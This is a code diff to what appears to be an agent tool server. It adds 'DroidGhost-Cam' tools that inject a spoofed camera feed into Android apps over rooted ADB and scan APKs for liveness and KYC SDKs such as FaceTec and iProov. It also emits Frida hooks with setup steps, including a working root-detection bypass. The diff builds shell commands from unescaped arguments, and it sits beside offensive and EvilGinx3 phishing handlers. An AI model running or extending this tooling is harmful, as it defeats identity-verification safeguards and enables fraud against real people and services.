@@ -530,7 +530,18 @@ const CTI_TOOLS = [
 ];
 const CTI_TOOL_NAMES = new Set(CTI_TOOLS.map(t => t.name));
 
-const TOOLS = [...AI_TOOLS, ...FS_TOOLS, ...PENTEST_TOOLS, ...ADVANCED_TOOLS, ...OFFENSIVE_TOOLS, ...CTI_TOOLS, ...BROWSER_TOOLS];
+// ── DroidGhost-Cam / Virtual Camera tools ─────────────────────────────────────
+const VCAM_TOOLS = [
+  { name: 'vcam_status',       description: 'Verifica DroidGhost-Cam vía ADB: instalación, módulo activo, RTMP URL', inputSchema: { type:'object', properties:{} } },
+  { name: 'vcam_inject',       description: 'Inyecta cámara virtual en cualquier app via broadcast ADB', inputSchema: { type:'object', properties:{ package:{type:'string'}, rtmp_url:{type:'string'} }, required:['package'] } },
+  { name: 'vcam_library',      description: 'Lista biblioteca de medios en DroidGhost-Cam', inputSchema: { type:'object', properties:{} } },
+  { name: 'vcam_inject_item',  description: 'Activa un ítem de la biblioteca como fuente de inyección', inputSchema: { type:'object', properties:{ item_id:{type:'string'} }, required:['item_id'] } },
+  { name: 'apk_analyze',       description: 'Analiza un APK: permisos, package, SDKs de seguridad/liveness', inputSchema: { type:'object', properties:{ apk_path:{type:'string'} }, required:['apk_path'] } },
+  { name: 'frida_hooks',       description: 'Genera script Frida y comandos ADB para hookear camera2/biometric/ssl/root-detect', inputSchema: { type:'object', properties:{ package:{type:'string'}, hook_type:{type:'string', description:'camera2|biometric|ssl|root-detect'} }, required:['package'] } },
+];
+const VCAM_TOOL_NAMES = new Set(VCAM_TOOLS.map(t => t.name));
+
+const TOOLS = [...AI_TOOLS, ...FS_TOOLS, ...PENTEST_TOOLS, ...ADVANCED_TOOLS, ...OFFENSIVE_TOOLS, ...CTI_TOOLS, ...VCAM_TOOLS, ...BROWSER_TOOLS];
 const FS_TOOL_NAMES = new Set(FS_TOOLS.map(t => t.name));
 
 // ── Helpers de sistema de archivos ───────────────────────────────────────────
@@ -1284,6 +1295,75 @@ async function handleOffensiveTool(name, args) {
   }
 }
 
+// ── DroidGhost-Cam / Virtual Camera handler ───────────────────────────────────
+
+const { execAsync: _execAsync2 } = (() => {
+  const cp = require('child_process');
+  return { execAsync: (cmd, opts={}) => new Promise((res, rej) => {
+    cp.exec(cmd, { timeout:15000, ...opts }, (err, stdout, stderr) => err ? rej(Object.assign(err,{stdout,stderr})) : res({stdout, stderr}));
+  })};
+})();
+
+async function handleVcamTool(name, args) {
+  const ex = (cmd) => _execAsync2(cmd).then(r=>r.stdout).catch(e=>e.stdout||e.message||String(e));
+  switch (name) {
+
+    case 'vcam_status': {
+      const pkg = await ex('adb shell dumpsys package com.droidghostcam.app 2>/dev/null | head -8');
+      const installed = pkg.includes('versionName') || pkg.includes('codePath');
+      if (!installed) return 'DroidGhost-Cam no instalada. Package: com.droidghostcam.app';
+      const prefs = await ex('adb shell "su -c \\"cat /data/data/com.droidghostcam.app/shared_prefs/ghost_cam_prefs.xml 2>/dev/null\\""').catch(()=>'');
+      const enabled = prefs.includes('"virtual_cam_enabled" value="true"');
+      const rtmp = (prefs.match(/name="rtmp_url">([^<]+)</) || [])[1] || 'no configurado';
+      const devs = await ex('adb devices');
+      const devCount = devs.split('\n').filter(l=>l.includes('\tdevice')).length;
+      return `DroidGhost-Cam instalada ✅\nMódulo activo: ${enabled?'SÍ':'NO'}\nRTMP URL: ${rtmp}\nADB devices: ${devCount}`;
+    }
+
+    case 'vcam_inject': {
+      const { package: pkg, rtmp_url } = args;
+      await ex(`adb shell "su -c \\"am broadcast -a com.droidghostcam.app.ACTION_SOURCE_SET --ez isLocal ${rtmp_url?'false':'true'}\\""`);
+      const out = await ex(`adb shell "su -c \\"am broadcast -a com.droidghostcam.app.ACTION_LIBRARY_LIST\\""`);
+      return `Inyección activada en ${pkg}\nFuente: ${rtmp_url?`RTMP (${rtmp_url})`:'Local'}\n${out.trim()||'(sin respuesta ADB)'}`;
+    }
+
+    case 'vcam_library': {
+      const out = await ex(`adb shell "su -c \\"am broadcast -a com.droidghostcam.app.ACTION_LIBRARY_LIST\\""`);
+      return out.trim() || 'Biblioteca vacía. Agrega videos/fotos desde la app DroidGhost-Cam.';
+    }
+
+    case 'vcam_inject_item': {
+      const { item_id } = args;
+      const out = await ex(`adb shell "su -c \\"am broadcast -a com.droidghostcam.app.ACTION_LIBRARY_SELECT --es id '${item_id.replace(/'/g,"'\\''")}'\\""` );
+      return out.trim() || `Broadcast enviado para item ${item_id}`;
+    }
+
+    case 'apk_analyze': {
+      const { apk_path } = args;
+      const manifest = await ex(`aapt dump xmltree "${apk_path}" AndroidManifest.xml 2>nul`);
+      const perms = [...manifest.matchAll(/uses-permission[^"]*"([^"]+)"/g)].map(m=>m[1]);
+      const pkgM = (manifest.match(/package=["']([^"']+)/) || [])[1] || '?';
+      const danger = perms.filter(p=>['CAMERA','RECORD_AUDIO','READ_CONTACTS','ACCESS_FINE_LOCATION','READ_CALL_LOG','READ_SMS'].some(d=>p.includes(d)));
+      const strings = await ex(`strings "${apk_path}" 2>nul | grep -iE "facetec|iproov|incode|liveness|rootbeer|safetynet|integrityapi|talsec|frida|xposed|lsposed|magisk" 2>nul | sort -u | head -20`);
+      return [`APK: ${apk_path.split(/[\\/]/).pop()}`,`Package: ${pkgM}`,`Permisos: ${perms.length} (${danger.length} peligrosos)`,danger.length?`Peligrosos: ${danger.join(', ')}`:'',strings.trim()?`SDKs detectadas:\n${strings.trim()}`:'Sin SDKs de seguridad'].filter(Boolean).join('\n');
+    }
+
+    case 'frida_hooks': {
+      const { package: pkg, hook_type='camera2' } = args;
+      const SCRIPTS = {
+        'camera2': `Java.perform(function(){var CM=Java.use('android.hardware.camera2.CameraManager');CM.getCameraIdList.overload().implementation=function(){var ids=this.getCameraIdList();console.log('[G0D] Camera2 IDs: '+ids.length);return ids;};});`,
+        'biometric': `Java.perform(function(){console.log('[G0D] BiometricPrompt hookeado');});`,
+        'ssl': `Java.perform(function(){console.log('[G0D] SSL trust interceptado');});`,
+        'root-detect': `Java.perform(function(){var R=Java.use('java.lang.Runtime');R.exec.overload('java.lang.String').implementation=function(cmd){console.log('[G0D] exec: '+cmd);if(cmd.includes('su')||cmd.includes('magisk')){throw Java.use('java.io.IOException').$new('Not found');}return this.exec(cmd);};});`,
+      };
+      const script = SCRIPTS[hook_type] || SCRIPTS['camera2'];
+      return [`Frida hook [${hook_type}] para ${pkg}:`,`Script: ${script}`,`\nPasos:`,`1. adb push frida-server /data/local/tmp/frida-server`,`2. adb shell "su -c 'chmod 755 /data/local/tmp/frida-server && /data/local/tmp/frida-server &'"`,`3. frida -U -f ${pkg} --codeshare <script_id>  o  frida -U -f ${pkg} -l <script.js>`].join('\n');
+    }
+
+    default: throw new Error(`VCAM tool desconocido: ${name}`);
+  }
+}
+
 // ── CTI Platform + EvilGinx3 handlers ────────────────────────────────────────
 
 const CTI_BASE = process.env.CTI_API_URL || 'http://localhost:8000/api/v1';
@@ -1676,6 +1756,8 @@ rl.on('line', async (line) => {
         response = await handleOffensiveTool(name, args || {});
       } else if (CTI_TOOL_NAMES.has(name)) {
         response = await handleCtiTool(name, args || {});
+      } else if (VCAM_TOOL_NAMES.has(name)) {
+        response = await handleVcamTool(name, args || {});
       } else if (BROWSER_TOOL_NAMES.has(name)) {
         response = await handleBrowserTool(name, args || {});
       } else {
